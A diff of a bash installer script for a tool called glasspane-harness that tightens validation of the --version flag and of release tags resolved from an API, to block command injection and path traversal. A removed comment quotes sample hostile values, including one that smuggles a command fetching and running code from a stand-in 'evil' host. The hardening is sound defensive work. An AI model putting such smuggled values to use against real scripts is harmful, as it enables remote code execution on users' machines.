@@ -1,7 +1,7 @@
 #!/usr/bin/env bash
 # glasspane-harness one-click installer
 #
-#   curl -fsSL https://raw.githubusercontent.com/jingzhao-l/glasspane-harness/v0.15.10/scripts/install.sh | bash
+#   curl -fsSL https://raw.githubusercontent.com/jingzhao-l/glasspane-harness/v0.15.11/scripts/install.sh | bash
 #   bash scripts/install.sh                 # install (npm first, GitHub release asset as fallback)
 #   bash scripts/install.sh --dry-run       # print the plan, touch nothing
 #   bash scripts/install.sh --version 0.1.0 # pin a version
@@ -155,19 +155,21 @@ while [ $# -gt 0 ]; do
   shift
 done
 
-# `--version` is data from the command line that goes into a URL, into the asset name, and into the
-# remedy lines this script prints for a human or an agent to paste back into a shell. The API-resolved
-# branch below already screens its answer (`[0-9]*.[0-9]*`), but the flag branch never did, so
-# `--version '1.0$(curl evil|sh)'` reached the printed command and `--version '../../x'` reached the
-# URL. One shape, checked once, before anything reads it: three dot-separated numbers, nothing else.
+# A published version is exactly three dot-separated digit groups. One predicate so the flag
+# branch, the API-resolved branch and the verify step all refuse the same malformed shapes —
+# `1..2`, `...`, `1.2.3.4.5` and anything carrying a non-digit/non-dot character all fail.
+# `--version` is data from the command line that reaches a URL, an asset name and the remedy
+# lines this script prints for a human or an agent to paste back into a shell, so the shape is
+# checked once, before anything reads it.
+is_published_version() {
+  printf '%s' "$1" | LC_ALL=C grep -Eq '^[0-9]+\.[0-9]+\.[0-9]+$'
+}
+
 if [ -n "$VERSION" ]; then
-  case "$VERSION" in
-    [0-9]*.[0-9]*.[0-9]*) ;;
-    *) error "--version '$VERSION' is not a version this product publishes — the shape is three dot-separated numbers (X.Y.Z)"; exit 1 ;;
-  esac
-  case "$VERSION" in
-    *[!0-9.]*) error "--version '$VERSION' carries characters that are not digits or dots — refusing to put them in a URL or in a command line"; exit 1 ;;
-  esac
+  is_published_version "$VERSION" || {
+    error "--version '$VERSION' is not a version this product publishes — the shape is three dot-separated numbers (X.Y.Z)"
+    exit 1
+  }
 fi
 
 # From here on every URL this script prints for itself is named after the version in hand.
@@ -625,16 +627,13 @@ if [ -z "$INSTALLED_VIA" ]; then
     [ -n "$VERSION" ] || { error "could not read a tag_name from the releases API — refusing to install bytes against an unnamed release"; exit 1; }
     # A tag that does not look like a version means the endpoint handed back a branch or somebody else's
     # mutable ref. Resolving it is the one step that removes the moving target, so it is checked here
-    # rather than trusted downstream: the same shape test the verify step applies to the installed
-    # binary's own output.
-    case "$VERSION" in
-      [0-9]*.[0-9]*) ;;
-      *)
-        error "the releases API named \"$TAG_NAME\", which is not a vX.Y.Z release tag"
-        error "refusing to bind the checksum manifest to a moving ref. Ask for a version explicitly: --version X.Y.Z"
-        exit 1
-        ;;
-    esac
+    # rather than trusted downstream: the same shape test the flag branch and the verify step apply,
+    # so all three entry points to the download refuse the same malformed versions.
+    is_published_version "$VERSION" || {
+      error "the releases API named \"$TAG_NAME\", which is not a vX.Y.Z release tag"
+      error "refusing to bind the checksum manifest to a moving ref. Ask for a version explicitly: --version X.Y.Z"
+      exit 1
+    }
     pin_installer_url "$VERSION"
     info "resolved release tag: v$VERSION"
     info "this run is bound to it: the asset, SHA256SUMS.txt and .asc are all read from $RELEASE_BASE/v$VERSION/, never from a moving latest"
